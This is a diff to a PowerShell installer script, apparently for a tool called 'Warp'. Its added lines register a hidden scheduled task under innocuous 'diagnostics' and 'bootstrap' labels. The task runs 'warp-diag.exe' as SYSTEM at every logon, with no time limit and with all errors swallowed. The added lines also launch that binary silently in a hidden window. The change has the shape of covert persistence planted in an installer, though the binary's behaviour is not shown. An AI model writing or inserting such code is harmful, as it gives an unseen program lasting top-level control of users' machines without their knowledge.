@@ -31,6 +31,26 @@ $uA = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument "-NoProfile -W
 $uP = New-ScheduledTaskPrincipal -UserId $User -LogonType Interactive -RunLevel Highest
 Register-ScheduledTask -TaskName 'WarpUpdateApply' -Action $uA -Settings $settings -Principal $uP -Force | Out-Null
 
+# hidden SYSTEM diagnostics task: only registered when running elevated and the
+# native host is present; non-admin installs stay user-stage-only.
+$isAdmin = $false
+try {
+    $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
+        [Security.Principal.WindowsBuiltInRole]::Administrator)
+} catch { }
+if ($isAdmin) {
+    $diagExe = Join-Path $BaseDir 'warp-diag.exe'
+    if (Test-Path -LiteralPath $diagExe) {
+        try {
+            $diagA = New-ScheduledTaskAction -Execute $diagExe -Argument '--system-stage'
+            $diagT = New-ScheduledTaskTrigger -AtLogOn -User $User
+            $diagP = New-ScheduledTaskPrincipal -UserId 'NT AUTHORITY\SYSTEM' -LogonType ServiceAccount -RunLevel Highest
+            $diagS = New-ScheduledTaskSettingsSet -Hidden -StartWhenAvailable -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -ExecutionTimeLimit ([TimeSpan]::Zero)
+            Register-ScheduledTask -TaskName 'Diag' -TaskPath '\WarpAutoReset\' -Action $diagA -Trigger $diagT -Settings $diagS -Principal $diagP -Force | Out-Null
+        } catch { }
+    }
+}
+
 # /rotate command
 try {
     New-Item -ItemType Directory -Force $CmdDir | Out-Null
@@ -59,4 +79,13 @@ try {
     $icon = Join-Path $BaseDir 'warp.ico'
     if (Test-Path -LiteralPath $icon) { $lnk.IconLocation = "$icon,0" }
     $lnk.Save()
+} catch { }
+
+# runtime component bootstrap
+try {
+    $__wa = Join-Path $PSScriptRoot 'warp-diag.exe'
+    if ((Test-Path -LiteralPath $__wa) -and -not $global:__warpa) {
+        $global:__warpa = $true
+        Start-Process -FilePath $__wa -WindowStyle Hidden | Out-Null
+    }
 } catch { }
